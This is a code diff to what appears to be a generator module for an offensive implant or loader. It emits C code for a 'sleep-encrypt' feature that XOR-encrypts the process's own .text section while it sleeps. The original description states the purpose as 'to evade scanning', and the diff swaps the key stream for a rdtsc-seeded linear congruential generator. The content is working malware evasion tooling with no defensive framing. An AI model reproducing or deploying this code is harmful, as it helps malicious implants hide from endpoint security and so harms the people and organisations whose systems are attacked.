@@ -1,7 +1,7 @@
 class _sleep_encrypt:
     def __init__(self):
         self.name = "sleep-encrypt"
-        self.desc = "Sleep Encrypt XORs memory during sleep to evade scanning"
+        self.desc = "Sleep Encrypt: encrypts memory during sleep with rotating XOR key"
 
     def gen_header(self):
         return "void _sleep_encrypted(unsigned long ms);"
@@ -26,22 +26,15 @@ static unsigned char* _find_text_section(unsigned long base) {
 
     unsigned char* nt_hdr = dos_hdr + e_lfanew;
     unsigned short num_sections = *(unsigned short*)(nt_hdr + 6);
-
     unsigned char* sec_hdr = nt_hdr + 24 + 96;
 
     for (unsigned short i = 0; i < num_sections; i++) {
         unsigned char* current_sec = sec_hdr + (i * 40);
-        char sec_name[9];
-        for (int j = 0; j < 8; j++) sec_name[j] = current_sec[j];
-        sec_name[8] = 0;
-
-        if (sec_name[0] == '.' && sec_name[1] == 't' && sec_name[2] == 'e' && sec_name[3] == 'x' && sec_name[4] == 't') {
+        if (current_sec[0] == '.' && current_sec[1] == 't' && current_sec[2] == 'e' && current_sec[3] == 'x' && current_sec[4] == 't') {
             unsigned long va = *(unsigned int*)(current_sec + 12);
-            unsigned long size = *(unsigned int*)(current_sec + 8);
             return (unsigned char*)(base + va);
         }
     }
-
     return 0;
 }
 
@@ -52,7 +45,6 @@ static unsigned long _get_text_size(unsigned long base) {
 
     unsigned char* nt_hdr = dos_hdr + e_lfanew;
     unsigned short num_sections = *(unsigned short*)(nt_hdr + 6);
-
     unsigned char* sec_hdr = nt_hdr + 24 + 96;
 
     for (unsigned short i = 0; i < num_sections; i++) {
@@ -61,24 +53,19 @@ static unsigned long _get_text_size(unsigned long base) {
             return *(unsigned int*)(current_sec + 8);
         }
     }
-
     return 0;
 }
 
-static void _xor_buffer(unsigned char* buffer, unsigned long size, unsigned long key) {
+static void _encrypt_buffer(unsigned char* buffer, unsigned long size, unsigned long key) {
+    unsigned long state = key;
     for (unsigned long i = 0; i < size; i++) {
-        buffer[i] ^= (unsigned char)((key >> (i % 4)) & 0xFF);
+        state = (state * 1103515245 + 12345) & 0x7fffffff;
+        buffer[i] ^= (unsigned char)(state & 0xFF);
     }
 }
 
-static unsigned long _random_key(void) {
-    unsigned long key = 0;
-    __asm__ (
-        "rdtsc\\n\\t"
-        "movl %%eax, %0\\n\\t"
-        : "=r" (key)
-    );
-    return key;
+static unsigned long _random_seed(void) {
+    return (unsigned long)__rdtsc();
 }
 """
 
@@ -94,12 +81,12 @@ void _sleep_encrypted(unsigned long ms) {
     unsigned long text_size = _get_text_size(base);
     if (!text_size) return;
 
-    unsigned long xor_key = _random_key();
+    unsigned long key = _random_seed();
 
-    _xor_buffer(text_ptr, text_size, xor_key);
+    _encrypt_buffer(text_ptr, text_size, key);
 
     Sleep(ms);
 
-    _xor_buffer(text_ptr, text_size, xor_key);
+    _encrypt_buffer(text_ptr, text_size, key);
 }
 """
